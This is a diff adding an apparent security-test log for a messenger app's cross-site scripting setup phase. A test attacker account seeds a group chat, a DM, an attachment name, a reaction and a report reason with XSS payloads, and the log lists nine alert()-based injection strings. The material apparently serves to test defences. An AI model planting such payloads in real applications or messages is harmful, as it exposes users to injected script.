@@ -1,0 +1,11 @@
+SEC-05, phase xss-setup, messenger v1 a9bb424, 2026-11-27T18:04:15.985Z
+   attacker x5_mwzaj9hf: profile 200
+   group 17 with alice, bob, mod: 201
+   message in the group: 201
+   attachment named <img src=x onerror=alert(7)>.png: stored as "_img src=x onerror=alert(7)_.png"; message 201
+   DM 18 with alice and the same message: 201
+   reaction "<b>" on alice's message: 200
+   report on alice's message with reason <svg/onload=alert(8)>: 201 (id 11)
+   payloads: {"P1":"<img src=x onerror=alert(1)>","P2":"\"><svg onload=alert(2)>","P3":"<script>alert(3)</script>","P4":"<iframe src=javascript:alert(4)>","P5":"<a href=\"javascript:alert(5)\">x5</a>","P6":"<img src=x onerror=alert(6)> https://a.test/\"onmouseover=\"alert(6) javascript:alert(6) <details open ontoggle=alert(6)>","P7":"<img src=x onerror=alert(7)>.png","P8":"<svg/onload=alert(8)>","P9":"<img src=x onerror=alert(9)>"}
+
+## Summary
